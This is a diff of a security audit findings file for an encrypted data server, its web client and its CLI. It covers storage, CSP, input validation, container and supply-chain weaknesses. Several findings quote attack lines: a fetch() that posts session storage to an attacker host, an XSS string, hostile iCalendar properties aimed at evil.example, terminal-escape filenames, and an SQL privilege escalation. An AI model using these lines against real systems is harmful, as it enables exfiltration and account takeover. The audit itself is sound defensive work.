-- Severity note: HTTP-10 Low, BLACKBOX-12 Low, RUNE-5 Info; kept Low. The CSP connect-src half of BLACKBOX-12 is WEB-4.
-- Where: application.properties:96-104 (filters `pwa` matching `/(?!api/|q/).*`, `fresh`, `kept`); REST responses from CommonService.runRequest; 404 pages of unknown paths carry a reduced CSP from another filter
-- Attacker position: Shared cache / local user of a browser or proxy; hostile content.
-- Attack: Inspect the headers of `/members/login`, `/members/fetchMembers` (vault, public keys), `GET /data/{id}`, `POST /api/v1/version`.
-- Evidence: `curl -si -XPOST .../members/login` -> only `content-length` and `Content-Type: application/json`; no nosniff on `POST /api/v1/version`. The content endpoints do send `Cache-Control: private, no-store`, nosniff, a locked-down CSP, CORP same-origin, `Referrer-Policy: no-referrer` (DataService.java:272-278).
-- Impact: Login responses (session token) and vault data may be stored by an intermediary or browser cache in odd setups; hardening only (POST responses are normally not cached, JSON is not sniffed by modern browsers).
-- Suggested fix: A JAX-RS response filter adding `Cache-Control: no-store` and `X-Content-Type-Options: nosniff` to everything under /api/v1.
-
-### INPUT-6: A Member's `publicKey` is stored unvalidated
-
-- Severity: Low (see note)
-- Status: Open (partly fixed in b4007a18): the public key must be text of an encoded key only (pattern and length); it is not parsed as a key of the stone's algorithm because the client convention is not an algorithm key.
-- Confirmation: CONFIRMED (PoC)
-- Found by: BLACKBOX-13; PoC folders: `.claude/scratch/review/blackbox/`
-- Severity note: Single report; the names half is INPUT-1.
-- Where: eds-core/.../managers/ProcessMemberManager.java:639, 840 (`setMemberKey(request.getPublicKey())`)
-- Attacker position: Any Member.
-- Attack: `updateMember {publicKey:"junk", displayName:"<img src=x onerror=alert(1)>"}`.
-- Evidence: Both 200; `trustees` of a Circle later returned `"publicKey": "junk"` for that Member. PoC: `blackbox/`.
-- Impact: Other clients that wrap secrets to this key fail or are misled; see also INPUT-9 (the marker row of an invitation has an invalid key too).
-- Suggested fix: Parse and size-check the public key as a key of the declared algorithm; keep output escaping in clients (tests with these strings).
-
-### INPUT-7: Documented rule "the new account name is not `admin`" is not implemented
-
-- Severity: Low
-- Status: Fixed (b4007a18): a rename to `admin` is refused; the documentation no longer claims the System Administrator rename is refused.
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-4; PoC folders: `.claude/scratch/review/authz/`
-- Severity note: Single report.
-- Where: ProcessMemberManager.updateOwnAccountName (~585): only checks that the name is free; the API doc of `updateMember` says 405 ILLEGAL_ACTION "The System Administrator account is renamed, or the new name is `admin`"
-- Attacker position: Authenticated Member.
-- Attack: `POST /members/updateMember` with passphrase credentials and `newAccountName: "admin"`.
-- Evidence: `{'returnCode': 200, "The Member 'admin' was successfully updated."}`, then login as `admin` works; renamed back with another passphrase update. The rename of the first System Administrator is allowed too (the stone treats it as the first account, not by name: doc mismatch only). PoC: `authz/`.
-- Impact: Any Member can take a name that looks like an administrator account (phishing in a Circle, support impersonation) where the doc promises it is refused.
-- Suggested fix: Enforce the documented rule (reserve `admin` and similar names case-insensitively, after the INPUT-1 normalisation) or fix the documentation.
-
-### DATA-2: A Circle can be left without any Administrator (the last Administrator may remove or demote themselves)
-
-- Severity: Low
-- Status: Fixed (b4007a18): the last Administrator of a Circle can not leave, be removed, demoted, deleted or invalidated.
-- Confirmation: CONFIRMED (PoC)
-- Found by: DATA-3; PoC folders: `.claude/scratch/review/data/`
-- Severity note: Single report.
-- Where: ProcessTrusteeManager.java:~300-318 (removeTrustee refuses only when the Circle has at most one Trustee of any level); `findCircleNamesOfLastTrustee` for deleting a Member (ProcessMemberManager.java:789); alterTrustee (:128-150) has no check that an ADMIN is left
-- Attacker position: The only Circle Administrator (by mistake or hostile), or any administrator racing another.
-- Attack: Circle c1 with alice (ADMIN), bob (WRITE), carol (READ): `POST /trustees/removeTrustee {circleId, memberId: alice}` as alice -> 200. Demoting the last ADMIN with alterTrustee is likewise not refused (not run).
-- Evidence: `The Trustee 'alice' was successfully removed from the Circle 'c1'.`; `select member_id, trust_level from eds_trustees` shows only WRITE and READ left. PoC: `data/`.
-- Impact: Nobody can add or remove Members, alter levels or delete the Circle any more except the System Administrator (delete only); the Circle is unmanageable while its data keeps counting towards the ceiling. Not a confidentiality problem.
-- Suggested fix: Refuse a removal, demotion or Member deletion that leaves no ADMIN trustee (under the Circle lock), like the last-Trustee rule.
+- Severity: Low; CONFIRMED
+- Status: Partly (703ce1c1, 996f91e0); rest: BLACKBOX4-9. this file on 2026-12-01: fixed with gaps (no connection cap, no header-read timeout); round-2 held as documented with gaps; round-3 HTTP3-1 slow bodies fixed 996f91e0 (held round 4); round-4 BLACKBOX4-9: a trickled header keeps a connection for ever
+- Where: eds-quarkus/src/main/resources/application.properties (idle/read timeouts; no connection cap, no header deadline)
+- Reproduction: Open connections and send an incomplete request head a byte at a time; a head trickled a byte every 50 s was still open after 152 s.
+- To close it: A header-read deadline (not possible with current Vert.x) or make the proxy templates' header timeouts and a per-address connection cap a documented requirement
+- Owner decision: header read deadline not possible with current Vert.x (mitigated in proxy templates): accept?
 
 ### DATA-3: Roles, trust levels and settings are not authenticated in the database: a user with write access promotes themselves without any key
 
-- Severity: Low
-- Status: Fixed (f9ed7aa8): the rows of members, trustees, invitations and settings carry an HMAC under a key derived from the MasterKey; the recovery wrapper is under the seal too; Circle rotation due, features and entries are not sealed yet (see CRYPTO-4); rollback of a whole old row, deletion and a restored database are documented limits.
-- Confirmation: CONFIRMED (PoC)
-- Found by: DATA-5; PoC folders: `.claude/scratch/review/data/`
-- Severity note: Single report.
-- Where: eds-core/src/main/resources/META-INF/eds-schema.sql (eds_trustees.trust_level, eds_members.member_role, eds_settings); SECURITY.md claims protection against a database thief (read), not against a writer, but the channel is "held to what the database's own tables are held to"
-- Attacker position: Database user with write access (not read-only).
-- Attack: `update eds_trustees set trust_level='ADMIN' where member_id=5 and circle_id=1` (carol was READ); then carol: `rotateCircle` accepted and `addTrustee {alice, ADMIN}` succeeds.
-- Evidence: Before `Only a Circle Administrator may perform this action.`, after `The Circle Secret ... is being rotated.` and `The Member 'alice' was successfully added as trustee`. PoC: `data/sql.sh`, `data/tamper.py`.
-- Impact: Authorization state is only as safe as database write access. Content stays unreadable without the Members' keys, but write and administration rights can be raised and settings changed (not signed either).
-- Suggested fix: Document the position; optionally seal trust_level and role with the MasterKey (MAC over member id, circle id and level) and check on read.
+- Severity: Low; CONFIRMED
+- Status: Partly (f9ed7aa8, 1a6f9dea, 505c7823, 4886af52, 1f798093); rest: CRYPTO4-1. round-2 broken (R2-CRYPTO-1, R2-CRYPTO-2, R2-CRYPTO-3, R2-DATA-2, R2-DATA-3, R2-DATA-4), held round 3; round-3 BLACKBOX3-6 (names unsealed) fixed 1f798093, held round 4; round-4 CRYPTO4-1: Circle and Data Object names not sealed (open)
+- Where: eds-schema.sql (eds_trustees.trust_level, eds_members.member_role, eds_settings), row seals (RowSeal)
+- Reproduction: update eds_trustees set trust_level='ADMIN' for a READ Member with SQL; that Member's rotateCircle and addTrustee {alice, ADMIN} then succeed.
+- To close it: Seal Circle and Data Object names (CRYPTO4-1)
+- Fix reviewed on iteration/round-2: 61d72185 (F3; combined tree RED)
 
 ### DATA-4: Concurrent change of one object ends in a 500 (deadlock, stale row or foreign key violation) instead of a clean refusal
 
-- Severity: Low
-- Status: Open (partly fixed in b4007a18): a lost race answers SERVICE_BUSY (503) with a fixed message; there is no retry, and no deterministic test of the deadlock or stale-row case.
-- Confirmation: CONFIRMED (PoC)
-- Found by: DATA-6; PoC folders: `.claude/scratch/review/data/`
-- Severity note: Single report.
-- Where: ProcessDataManager.java:~190-210 (moveData: delete of the old metadata after the copy; the second of two concurrent moves fails at flush with `Unexpected row count (expected 1 but was 0)`), ~240-255 (deleteData deadlock with an overlapping move/copy/thumbnail), DataDao.deleteThumbnails vs thumbnail PUT (`metadata_parent_fk` violation)
-- Attacker position: Authenticated Member with WRITE.
-- Attack: `data/churn.py`: 6 workers doing add/upload/move/rename/copy/cross-circle move/delete/thumbnail on the same objects.
-- Evidence: 3 x `/data/moveData ... 500` (`ARJUNA016053 Could not commit transaction`, `OptimisticLockException ... delete from eds_metadata`), 1 x `/data/deleteData 500` (`deadlock detected`), 4 x `metadata_parent_fk` violation; all rolled back. Afterwards the stored bytes of both Circles equalled the sum of the parts, no orphan rows, all 219 objects downloaded and decrypted, all `sanity_status` OK.
-- Impact: Data stays consistent (constraints and rollback hold), but the answers are 500 with log noise, and a hostile Member can raise ERROR log volume and lock waits at will.
-- Suggested fix: Map SQLState 40P01, 40001 and the stale-state exception to a retry/409 answer; take the content lock before the copy in move.
-
-### WEB-2: Calendar export and re-export pass a peer's unknown iCalendar lines through unchanged (ATTACH, URL, VALARM with ACTION)
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: RUNE-1; PoC folders: `.claude/scratch/review/rune/`
-- Severity note: Single report.
-- Where: eds-quarkus/src/main/webui/src/features/calendar.ts:344-366 (parseEvent puts every unknown line, including nested VALARM blocks, into `other`), :496 (writeEvent writes `other` back), :521 (writeCalendar); components/calendar-pane.ts:1327 (the `.ics` download)
-- Attacker position: Authenticated Member with write access to a Circle's calendar (hostile Circle member).
-- Attack: Add a calendar entry whose ICS holds `ATTACH:https://evil.example/track.png`, `URL:https://evil.example/phish` and `BEGIN:VALARM / ACTION:PROCEDURE / ATTACH:file:///usr/bin/calc / TRIGGER:-PT5M / END:VALARM`. A victim uses "export calendar" and opens the `.ics` in a desktop calendar app.
-- Evidence: `node rune/ics.mjs` (Node 24 imports calendar.ts): parseEvent then writeCalendar prints the ATTACH, URL and the whole VALARM block inside the exported VCALENDAR. In the browser the event shows as text only, no markup injected.
-- Impact: Rune shows nothing wrong, but the exported file (with the Rune PRODID, which gives it undeserved trust) carries attacker-chosen properties into other software: calendar apps honouring ACTION:PROCEDURE/EMAIL, fetching ATTACH (tracking, SSRF-like), or showing URL links.
-- Suggested fix: On export, ideally on parsing, allow only a whitelist (UID, DTSTAMP, DTSTART, DTEND, SUMMARY, LOCATION, DESCRIPTION, RRULE, X-EDS-*); drop nested components and anything with ATTACH, URL, ORGANIZER, ATTENDEE, ACTION.
-
-### WEB-3: Session token (and the status keys of other stones) in web storage, readable by any script of the origin
-
-- Severity: Low (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: RUNE-3; PoC folders: `.claude/scratch/review/rune/`
-- Severity note: Single report; defence in depth, no XSS found.
-- Where: session.ts:20-33 (`sessionStorage['eds.session']` = token, account name, member ID, in clear); stones.ts:21-30 (`localStorage['rune.stones.<memberId>']` with address and status key of other stones, kept after logout); e2e/device.ts (IndexedDB account key, non-extractable, kept after logout by design); settings.ts, reporter.ts (seen public keys, chamber list in localStorage)
-- Attacker position: Hostile content in the browser (XSS; none found) or someone with the device profile.
-- Attack: Set `sessionStorage.eds.session` from outside and Rune starts logged in as that Member; the same read is available to any script of the origin. The status keys in localStorage survive logout.
-- Evidence: `rune/cdp.mjs`: after `sessionStorage.setItem('eds.session', ...)` and reload the app shows "admin · System Administrator".
-- Impact: A future XSS would hand over a token valid for the whole session lifetime (default 480 minutes); status keys remain on shared devices.
-- Suggested fix: Keep the token in memory (a reload logs in again, or a short-lived refresh in an HttpOnly cookie); remove or encrypt `rune.stones.*` on logout; add Trusted Types (WEB-4).
-
-### WEB-4: CSP allows `connect-src https:` and has no Trusted Types or COOP, so a future XSS could exfiltrate everything
-
-- Severity: Low (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC: header read from the running stone)
-- Found by: RUNE-4, BLACKBOX-12 (partly); PoC folders: `.claude/scratch/review/rune/`, `.claude/scratch/review/blackbox/`
-- Severity note: Both Low; the missing-headers half of BLACKBOX-12 is INPUT-5.
-- Where: eds-quarkus/src/main/resources/application.properties:96-104 (CSP header)
-- Attacker position: Hostile content in a browser (needs an XSS first).
-- Attack: Any injected script can `fetch('https://attacker/...', {method:'POST', body: sessionStorage...})`: allowed by `connect-src 'self' https: http://localhost:* http://127.0.0.1:*` (the wildcard exists for the Stones status window, stones.ts:60-66).
-- Evidence: `curl -si localhost:18105/` shows that header; no `require-trusted-types-for 'script'`, no `Cross-Origin-Opener-Policy`, no HSTS. Otherwise the CSP is sound (see Checked and found sound).
-- Impact: Removes the one barrier between an XSS and data exfiltration; `http://localhost:*` also lets a page talk to any local service.
-- Suggested fix: Ship `require-trusted-types-for 'script'; trusted-types default` (the only sinks are the 5 `innerHTML` assignments of constant SVG markup: avatars.ts:67, unavailable.ts:50, call-button.ts:41, chat-pane.ts:683); let the Stones window use a user-set additional connect origin instead of all of https: (or serve a stricter CSP when no stones are configured); add COOP `same-origin` and HSTS in the proxy doc.
-
-### CLI-3: The file name chosen by the server is the local file name; no control, Windows or special-name filtering
-
-- Severity: Low
-- Status: Fixed (002936da): the server-chosen name is cleaned, no symlink is followed, `--force` is needed to overwrite.
-- Confirmation: CONFIRMED (PoC) for control characters; SUSPECTED for Windows names
-- Found by: OPS-3; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/service/rune.go:112 (`LocalName` replaces only `/`, `\`, NUL, and "", ".", ".."); used by commands/transfer.go:433, 447 and tui/io.go:439
-- Attacker position: Member who names a file.
-- Attack: Upload a file named `ev\x1b]0;X\x07\x1b[31m.txt`; the victim runs `tolk get`. On Windows (a supported build target) `NUL`, `CON`, `a:stream` (NTFS alternate data stream) or names with trailing dot or space are not handled (the stone and Tolk's upload accepted `NUL`).
-- Evidence: `ls -b` in the download directory showed `ev\033]0;GETPWN\a\033[31m.txt`, mode 0600. Dotfile names are not a vector: Tolk hides them in listings, refuses them on upload, and `tolk get room/.bash_profile` answered "There is no .bash_profile".
-- Impact: Files with terminal-hostile names land in the victim's directory (a later `ls` prints the sequences raw); Windows device or stream names can write elsewhere or lose data.
-- Suggested fix: In `LocalName` replace control characters and, on Windows, reserved names, `:` and trailing dot or space; derive `.eds-part` names from the sanitised name.
-
-### CLI-4: Invitation link (token and chamber secret) is taken as a command-line argument
-
-- Severity: Low
-- Status: Fixed (002936da): the invitation link comes from stdin, an environment variable or a prompt; as an argument it warns.
-- Confirmation: CONFIRMED (PoC)
-- Found by: OPS-5; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/commands/account.go:168-250 (`tolk accept <link>`); RUNNING.md:1385 claims secrets are never taken from a flag
-- Attacker position: Another local user of the host (`ps`, /proc), or anyone reading shell history or process accounting.
-- Attack: While the invitee is at the passphrase prompt, read /proc/<pid>/cmdline.
-- Evidence: `CMDLINE: .../tolk accept http://localhost:18106/#invite=eyJuIjoiYm9iIiwidCI6...` (`ops/acc.py`). The link holds the single-use token (and for a chamber the invite secret), valid 7 days.
-- Impact: A local user who sees it can accept the invitation first and take the account (AUTH-5), or read a chamber.
-- Suggested fix: Accept the link on standard input or `--link-stdin` (as the passphrases do), or at a prompt; say so in the docs.
-
-### CLI-5: Container passphrase has no strength rule, and TOLK_KDF_ITERATIONS lowers the KDF cost in the release binary
-
-- Severity: Low
-- Status: Fixed (002936da): the container passphrase gets the strength rule; the iteration override is gone from release code (minimum 600,000).
-- Confirmation: CONFIRMED (PoC)
-- Found by: OPS-6; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds-cli/internal/commands/container.go:17-21, 52-55 (only "not empty"); internal/config/config.go:117 (iterations read from the file without limits)
-- Attacker position: Someone with a copy of config.json (backup, synced folder, stolen laptop); an environment that sets TOLK_KDF_ITERATIONS.
-- Attack: Offline guessing against PBKDF2-600k of a short passphrase; the container holds every stone passphrase and account key in clear inside.
-- Evidence: `tolk init` with a passphrase file holding `a` succeeded; `TOLK_KDF_ITERATIONS=1 tolk init` wrote `"iterations": 1` into config.json (default write 600000). PoC: `ops/`.
-- Impact: The container is only as strong as the passphrase chosen, and silently gets a weak KDF if the variable is set (meant for tests).
-- Suggested fix: Apply the same entropy rule as the stone (and see CRYPTO-1), warn below a minimum; honour TOLK_KDF_ITERATIONS only in test builds and refuse to open or write containers below a floor (say 100000).
-
-### OPS-1: Plain HTTP stays enabled by default even when a TLS certificate is configured; no HSTS; redirect mode follows the Host header
-
-- Severity: Low
-- Status: Fixed (703ce1c1): with a certificate plain HTTP redirects (308) to `eds.public.host`, never the Host header; HSTS on HTTPS.
-- Confirmation: CONFIRMED (PoC)
-- Found by: HTTP-7; PoC folders: `.claude/scratch/review/http/`
-- Severity note: Single report.
-- Where: eds-quarkus/src/main/resources/application.properties: `quarkus.http.insecure-requests=${EDS_INSECURE_REQUESTS:enabled}`; no `quarkus.http.hsts` / Strict-Transport-Security anywhere
-- Attacker position: Network attacker between client and stone.
-- Attack: With EDS_TLS_CERT/KEY set and EDS_INSECURE_REQUESTS unset both ports serve the API; credentials in JSON bodies and the Bearer session are readable on port 8080. With `EDS_INSECURE_REQUESTS=redirect` the redirect target is built from the Host header.
-- Evidence: `curl -H 'Host: evil.example' -XPOST localhost:18103/api/v1/members/login?x=1` -> `301 Location: https://evil.example:18443/api/v1/members/login?x=1`; HTTPS responses carry no Strict-Transport-Security. Misconfigured TLS (cert without key, missing file) fails closed at startup; `EDS_INSECURE_REQUESTS=disabled` leaves only HTTPS; TLS 1.0/1.1 refused by JVM defaults. PoC: `http/` (TLS variant on 18443).
-- Impact: Downgrade/strip-able first request (inherent to redirect); a malicious Host redirects only the requester themselves; mostly hardening.
-- Suggested fix: Default to `redirect` (or `disabled`) as soon as a certificate is configured; add `Strict-Transport-Security` to HTTPS responses; for the redirect use a configured public host name instead of the Host header.
-
-### OPS-2: eds.sh and container-store.sh do not check the ownership or mode of what they use in /tmp
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (PoC) that no check exists; the attack needs a second local user
-- Found by: OPS-7; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: accessories/podman/container-store.sh:21-23 (`${XDG_RUNTIME_DIR:-/tmp}/eds-containers-<uid>`, `mkdir -p`, no chmod, no owner check); eds.sh:412 uses `mktemp -d` (sound)
-- Attacker position: Another local user of the host, when XDG_RUNTIME_DIR is not set (ssh without a systemd session, cron, some CI).
-- Attack: Pre-create `/tmp/eds-containers-<victimuid>` mode 777 or owned by the attacker; Podman's runroot (container state, sockets, lock files) is then in a directory the attacker controls.
-- Evidence: With XDG_RUNTIME_DIR unset and a pre-existing mode 777 directory, `edsContainerStore` wrote `runroot = "/tmp/eds-containers-1000"` into storage.conf and went on, directory still drwxrwxrwx. PoC: `ops/lib.sh`.
-- Impact: Tampering with or reading the victim's container runtime state; at least denial of service.
-- Suggested fix: Create with `install -d -m 700` and verify owner and mode as Tolk does for its socket directory; fall back to a directory under the project when XDG_RUNTIME_DIR is missing.
-
-### OPS-3: eds.sh creates the logs directory and log files readable by other users; eds.env mode is neither set nor checked
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (PoC) for the logs; SUSPECTED for the eds.env content
-- Found by: OPS-8; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: eds.sh:821 (`mkdir -p "${logsDir}"` without umask; the `stone` script uses `umask 077` at :1133); RUNNING.md:281-296 (eds.env holds `EDS_DB_PASSWORD`, no `chmod 600` advice, eds.sh never checks it)
-- Attacker position: Local user of the host.
-- Attack: Read the logs directory and eds.env.
-- Evidence: `accessories/podman/logs` is `drwxrwxr-x`, eds.log `-rw-r--r--`. The log content holds route timings and thread names only; no account names, sessions, tokens or credentials appeared, also not after hostile login/JSON/header requests. eds.env is whatever the editor's umask gives.
-- Impact: Logs are low value today; the database password in eds.env may be world-readable.
-- Suggested fix: `umask 077` for the logs directory in eds.sh, warn in `eds.sh start` when eds.env is not 600, add the chmod to RUNNING.md.
-
-### OPS-4: Container hardening is minimal (default capabilities, writable root file system, writable jar, unpinned base image, no process-level flags)
-
-- Severity: Low (see note)
-- Status: Open
-- Confirmation: SUSPECTED (read from Containerfile and run arguments; no container was started)
-- Found by: OPS-9, CRYPTO-19 (partly); PoC folders: `.claude/scratch/review/ops/`, `.claude/scratch/review/crypto/`
-- Severity note: Both Info/Low; kept Low. The heap-wiping half of CRYPTO-19 is CRYPTO-6.
-- Where: accessories/podman/Containerfile:44-47 (`chown -R eds:eds /app` makes the jar writable by the app user), :20 (`FROM ...:25-jre-alpine` by tag, `apk upgrade` at build time), plain `java -jar` (no -XX:+DisableAttachMechanism, no `ulimit -c 0`, no -XX:+ExitOnOutOfMemoryError, no swap policy); eds.sh:826-836 and accessories/podman/stone:1140-1150 (no `--cap-drop=ALL`, `--security-opt no-new-privileges`, `--read-only` with a tmpfs, `--pids-limit`, memory limit); Containerfile sets `QUARKUS_MANAGEMENT_HOST=0.0.0.0`
-- Attacker position: Someone who gets code execution in the stone process; anyone with a core or heap dump.
-- Attack: n/a (reading).
-- Evidence: Reading only. The user is non-root (UID 1001, rootless Podman, `keep-id`), which is good.
-- Impact: A compromised process can rewrite /app/eds.jar for persistence and keeps NET_RAW and other default capabilities; core dumps and attach expose secrets (CRYPTO-6); the management port (health only) is bound to every interface in the container: not published by eds.sh or `stone`, but exposed pod-wide in Kubernetes or with `--network host`.
-- Suggested fix: `COPY --chown=root:root --chmod=444` for the jar; run with `--cap-drop=ALL --security-opt=no-new-privileges --read-only --tmpfs /tmp`, resource limits, `ulimit -c 0`, no attach, no swap; pin the base image by digest.
-
-### OPS-5: Supply chain gaps: no Go vulnerability scan, no Maven wrapper checksum, unverified Node download, CI actions not pinned
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (read of the files)
-- Found by: OPS-10; PoC folders: `.claude/scratch/review/ops/`
-- Severity note: Single report.
-- Where: .github/workflows/build.yml (actions by mutable tag `@v4`, `@v0`, `@v6`; `permissions:` block commented out at lines 9-10; Grype scans the Maven, npm and container SBOMs only: no govulncheck or Go SBOM for Tolk, which ships binaries); .mvn/wrapper/maven-wrapper.properties (no `distributionSha256Sum`); eds.sh:594 (`curl` of the Node archive from nodejs.org without a check against SHASUMS256); eds-cli/target/dist/SHA256SUMS is unsigned
-- Attacker position: Compromise of an action, the Maven mirror path, or the download.
-- Attack: n/a (configuration review).
-- Evidence: Reading only. Pinning itself is good: package.json has exact versions, vendor/ holds the Go modules (go.mod pins bubbletea 2.1.0, lipgloss 2.0.6, x/term 0.48.0, x/sys 0.50.0), Maven versions are properties, Tolk is built with go1.26.8. CVE databases could not be checked offline, so no known-vulnerable version is claimed.
-- Impact: A changed action or Node archive runs in the build; a vulnerable Go module in Tolk is not noticed.
-- Suggested fix: Uncomment `permissions: contents: read`, pin actions by commit SHA, add `govulncheck` and a Go SBOM to CI, add the wrapper checksum, verify the Node archive against SHASUMS256, sign the release checksums.
-
-### OPS-6: Failed logins, locks and busy answers leave no audit trail
-
-- Severity: Low
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: CRYPTO-15; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: services/CommonService.java:runRequest (a refused login is `INFO ... completed in N ms`, no name, no result), core/AuthLimitBean (no log), PassphraseLimit (summary line only)
-- Attacker position: Logs / operator view (detection gap).
-- Attack: n/a.
-- Evidence: stone.log after hundreds of wrong logins and a lock: only `INFO .../members/login completed in 233 ms`, identical to a success; the lock itself is not logged. PoC: `crypto/stone.log`.
-- Impact: Brute-force attempts, a lock of the administrator and enumeration (AUTH-3) cannot be seen or alerted on.
-- Suggested fix: Log (without passphrase or session) the outcome, account (hashed or trimmed), source address and lock state of every refused credential check at WARN with a rate limit.
-
-### CRYPTO-6: Secrets are not wiped from the heap
-
-- Severity: Info (see note)
-- Status: Open
-- Confirmation: SUSPECTED (code reading)
-- Found by: CRYPTO-19; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report; its container-flag half is OPS-4.
-- Where: jce/Crypto.java:derivePasswordKey (PBEKeySpec not cleared; the key lives in SecretKeySpec which cannot be wiped; JSON turns passphrase and session token into Strings before the byte[]), jce/MasterKey.java (`lock()` only drops the reference), CircleRotations/RotationBean (unwrapped Circle Secrets stay in memory for a job)
-- Attacker position: Anyone who obtains a heap dump, core dump or swap page of the stone.
-- Attack: n/a (code reading).
-- Evidence: Code reading only.
-- Impact: A heap dump, core dump or swap page holds the MasterKey, Circle Secrets, session keys and recent passphrases. Normal for a JVM, but it should be an explicit operator requirement (no swap, no core dumps, no attach, restricted ptrace).
-- Suggested fix: Document the requirement; clear PBEKeySpec; keep long-lived keys in a Destroyable wrapper where possible.
-
-### CRYPTO-7: Key derivation details deviate from common practice
-
-- Severity: Info
-- Status: Open
-- Confirmation: SUSPECTED (code reading)
-- Found by: CRYPTO-20; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: Crypto.java:generateSecretChars (each byte cast to a char: bytes at or above 0x80 become U+FF80..U+FFFF, which PBEKeySpec UTF-8 encodes as three bytes, so the PBKDF2 input is not the passphrase bytes and cannot be reproduced by another implementation); no Unicode normalisation of passphrases; KeyAlgorithm.PBE_GCM_256 is PBKDF2-HMAC-SHA512 (not memory-hard; OWASP accepts it at 210000 iterations, prefers Argon2id); MasterKey.peersKey roots a derivation in the HMAC subkey instead of HKDF-Expand from the PRK; StatusManager.checksum stores status keys as unkeyed SHA-512 (256-bit random keys, safe but inconsistent with the HMAC-by-MasterKey used for sessions and invitations); entropy-estimator input beyond 512 symbols is ignored
-- Attacker position: n/a (portability and design review).
-- Attack: n/a.
-- Evidence: Code reading only.
-- Impact: Interoperability and portability (a client cannot derive the same key; a passphrase typed on two platforms in different Unicode forms fails); no direct break.
-- Suggested fix: Pass UTF-8 bytes to a PBKDF2 implementation directly or normalise NFKC and encode UTF-8; plan Argon2id for the next format version while the schema is not frozen.
-
-### CRYPTO-8: What the database shows without the MasterKey: names and exact sizes in clear
-
-- Severity: Info
-- Status: By design
-- Decision (owner, 2026-11-30): a certain level of unencrypted metadata is allowed. Content must be encrypted; names may stay as they are, as that is feature dependent. A feature which needs more privacy adds a dot folder at the root holding encrypted metadata and shows an anonymised file name, which the view replaces with the real one (the idea for a secured file exchange and for a ticket feature with files and a chat per ticket). Exact sizes were not discussed: padding to chunk or bucket sizes stays an optional hardening, owner decides. SECURITY.md should state which metadata is in clear.
-- Confirmation: SUSPECTED (schema reading)
-- Found by: CRYPTO-22; PoC folders: `.claude/scratch/review/crypto/`
-- Severity note: Single report.
-- Where: eds-core/src/main/resources/META-INF/eds-schema.sql: eds_metadata.name/name_lower (clear except in "chambers"), eds_members.name/settings/avatar, eds_circles.name, eds_data_parts length (plaintext + 16 bytes per 64 KiB chunk + 44 header, no padding), sanity checksum (SHA-512 of the ciphertext, not a MAC)
-- Attacker position: Someone with read access to the database.
-- Attack: Read the tables.
-- Evidence: Schema reading only.
-- Impact: A database reader sees folder/file names, Circle names, membership and exact object sizes; encryption protects content, not structure.
-- Suggested fix: State it in SECURITY.md; optional padding to chunk or bucket sizes; encrypt names unless the client handles them (chambers).
-
-### CRYPTO-9: Download token is a bearer secret in the URL query, valid 60 minutes by default
-
-- Severity: Info (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: CRYPTO-18, BLACKBOX-14 (partly); PoC folders: `.claude/scratch/review/crypto/`, `.claude/scratch/review/blackbox/`
-- Severity note: Both Info. Contradiction: CRYPTO-18 says 60 minutes, BLACKBOX-14(e) says about 1-2 minutes; the code default is 60 minutes (checked). CRYPTO-18 also says the content responses lack Cache-Control and Referrer-Policy; HTTP-10, RUNE and the code (DataService.java:272-278) show `private, no-store` and `no-referrer` are sent on them.
-- Where: managers/MediaManager.java:downloadToken/openDownloadToken, services/DataService (GET /data/{id}/content?token=); StandardSetting DOWNLOAD_TOKEN_LIFETIME = 60 minutes
-- Attacker position: Anyone who sees a URL (browser history, proxy, access log).
-- Attack: A token from `POST /data/{id}/token` opens `GET /data/{id}/content?token=...` (200, content) for anyone holding the URL.
-- Evidence: It holds the one object key, is sealed with the MasterKey wrap key and the object id as AAD, and is refused after the Trustee is removed (`403 ... not permitted to Fetch Data`) and after its Session ends; binding, expiry and revocation hold (AUTHZ, HTTP and RUNE checked the same). PoC: `crypto/`.
-- Impact: URLs end up in history, proxies and access logs; the object stays readable to whoever has the URL until expiry.
-- Suggested fix: Shorter default (a few minutes); keep the token out of request logs.
-
-### INPUT-8: Display names can copy another Member's name
-
-- Severity: Info (see note)
-- Status: Open
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-7; PoC folders: `.claude/scratch/review/authz/`
-- Severity note: Single report. The owner's recorded decision is that display names are not unique, never empty, plain text, with "(username)" only in the room member view; listed Open because of the rule that everything starts Open.
-- Where: ProcessMemberManager.applyDisplayName, AbstractRequest.checkValidDisplayName (not unique by decision)
-- Attacker position: Authenticated Member.
-- Attack: `updateMember` with `displayName: "alice"` or `"System Administrator"`.
-- Evidence: Accepted (`erin` shown as `alice`); only Cc and Cf characters are refused; in the trustee list the account name is a separate field. PoC: `authz/`.
-- Impact: Impersonation in clients which show only the display name (chat, calendar); with AUTH-7 one person can make many such identities.
-- Suggested fix: Keep the "(username)" suffix wherever the display name is shown next to other people's content; consider refusing a display name equal to another Member's account name.
-
-### INPUT-9: Adding a pending-invitation account as Trustee (or Circle administrator) ends in HTTP 500 with an internal message
-
-- Severity: Info
-- Status: Fixed (b4007a18): a clean refusal for an account with a pending invitation.
-- Confirmation: CONFIRMED (PoC)
-- Found by: AUTHZ-8; PoC folders: `.claude/scratch/review/authz/`
-- Severity note: Single report.
-- Where: ProcessTrusteeManager.addTrustee (`dao.find(MemberEntity.class, memberId)` accepts the marker row of an invitation), wrapCircleKey -> MemberKeyPair.Public.fromArmored; same for `createCircle` with `memberId` of the System Administrator
-- Attacker position: Circle administrator.
